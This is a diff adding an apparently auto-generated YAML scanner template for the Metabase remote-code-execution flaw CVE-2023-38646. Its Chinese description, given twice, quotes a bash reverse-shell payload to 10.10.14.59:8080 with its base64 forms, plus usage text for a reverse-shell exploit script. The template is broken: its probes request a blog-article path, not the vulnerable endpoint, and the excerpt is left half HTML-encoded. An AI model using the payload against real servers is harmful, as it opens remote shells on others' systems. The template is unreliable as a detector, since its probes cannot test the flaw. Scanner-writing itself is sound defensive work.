@@ -1,0 +1,129 @@
+Id:
+VulnIde: 'vuln-Tss-5805'
+Name: 'Metabase 远程代码执行漏洞（CVE-2023-38646）'
+CVEId: 'CVE-2023-38646'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/2023/07/22/pre-auth-rce-metabase/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/2023/07/22/pre-auth-rce-metabase/]'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Metabase 远程代码执行漏洞（CVE-2023-38646）
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2023-38646%3C/p%3E
+  %3Cp%3E原始脚本来源于%3Ca href="https://github.com/securezeron/CVE-2023-38646"%3Esecurezeron%3C/a%3E%3C/p%3E
+  %3Cp%3E我在测试过程中发现该poc生成的反向shell在经过base6编码后因为末尾的'='字符导致利用失败。对它稍作修改解决了这个问题。%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E#原始的生成reverse shell负载的代码
+  >>> base64.b64encode("bash -i >&/dev/tcp/10.10.14.59/8080 0>&1".encode()).decode()
+  'YmFzaCAtaSA+Ji9kZXYvdGNwLzEwLjEwLjE0LjU5LzgwODAgMD4mMQ=='
+  #修改后的生成reverse shell负载的代码没有‘=’
+  >>> base64.b64encode("bash -i > &/dev/tcp/10.10.14.59/8080 0>&1 ".encode()).decode()
+  'YmFzaCAtaSA+ICYvZGV2L3RjcC8xMC4xMC4xNC41OS84MDgwIDA+JjEg'
+  %3C/pre%3E
+  %3Ch2%3E用法%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E└─# python CVE-2023-38646-POC.py -h 
+  usage: CVE-2023-38646-POC.py [-h] [--ip IP] [--list LIST]
+  Check setup token
+  options:
+   -h, --help show this help message and exit
+   --ip IP IP address
+   --list LIST Filename containing list of IP addresses
+  └─# python CVE-2023-38646-Reverse-Shell.py -h 
+  usage: CVE-2023-38646-Reverse-Shell.py [-h] [--rhost RHOST] [--lhost LHOST] [--lport LPORT]
+  Check setup token
+  options:
+   -h, --help show this help message and exit
+   --rhost RHOST Metabase server IP address (including http://
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-10392）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110392
+  https://github.com/yxl2001/CVE-2023-38646
+  https://github.com/securezeron/CVE-2023-38646
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Metabase 远程代码执行漏洞（CVE-2023-38646）
+    Description: |
+      【语料描述】Metabase 远程代码执行漏洞（CVE-2023-38646）
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2023-38646%3C/p%3E
+      %3Cp%3E原始脚本来源于%3Ca href="https://github.com/securezeron/CVE-2023-38646"%3Esecurezeron%3C/a%3E%3C/p%3E
+      %3Cp%3E我在测试过程中发现该poc生成的反向shell在经过base6编码后因为末尾的'='字符导致利用失败。对它稍作修改解决了这个问题。%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E#原始的生成reverse shell负载的代码
+      >>> base64.b64encode("bash -i >&/dev/tcp/10.10.14.59/8080 0>&1".encode()).decode()
+      'YmFzaCAtaSA+Ji9kZXYvdGNwLzEwLjEwLjE0LjU5LzgwODAgMD4mMQ=='
+      #修改后的生成reverse shell负载的代码没有‘=’
+      >>> base64.b64encode("bash -i > &/dev/tcp/10.10.14.59/8080 0>&1 ".encode()).decode()
+      'YmFzaCAtaSA+ICYvZGV2L3RjcC8xMC4xMC4xNC41OS84MDgwIDA+JjEg'
+      %3C/pre%3E
+      %3Ch2%3E用法%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E└─# python CVE-2023-38646-POC.py -h 
+      usage: CVE-2023-38646-POC.py [-h] [--ip IP] [--list LIST]
+      Check setup token
+      options:
+       -h, --help show this help message and exit
+       --ip IP IP address
+       --list LIST Filename containing list of IP addresses
+      └─# python CVE-2023-38646-Reverse-Shell.py -h 
+      usage: CVE-2023-38646-Reverse-Shell.py [-h] [--rhost RHOST] [--lhost LHOST] [--lport LPORT]
+      Check setup token
+      options:
+       -h, --help show this help message and exit
+       --rhost RHOST Metabase server IP address (including http://
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-10392）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-10392)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-10392). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
